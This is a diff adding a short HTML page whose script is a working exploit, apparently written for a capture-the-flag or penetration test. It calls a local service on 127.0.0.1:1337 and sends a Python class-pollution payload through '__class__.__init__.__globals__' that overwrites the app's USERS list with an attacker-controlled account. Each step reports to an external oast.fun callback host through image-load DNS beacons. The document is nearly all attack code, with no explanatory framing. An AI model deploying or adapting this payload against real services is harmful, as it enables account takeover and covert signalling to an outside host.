@@ -1,0 +1,13 @@
+<!doctype html><html><body><script>
+function dns(s){var i=new Image();i.src="http://"+s+".d8vb2622jl54bl0od83gb4zfnrfw67cx4.oast.fun/x";}
+dns("start");
+fetch("http://127.0.0.1:1337/get_stations").then(function(r){return r.json();}).then(function(st){
+  dns("gotstations-"+st.length);
+  return fetch("http://127.0.0.1:1337/update_station",{method:"POST",
+    headers:{"Content-Type":"text/plain"},
+    body:JSON.stringify({station_id:st[0].station_id,
+      "__class__":{"__init__":{"__globals__":{"USERS":[
+        {"username":"pwn@pwn.io","password":"pwnpass"}]}}}})});
+}).then(function(r){return r.text();}).then(function(t){dns("updatedone");})
+ .catch(function(e){dns("err");});
+</script>ok</body></html>
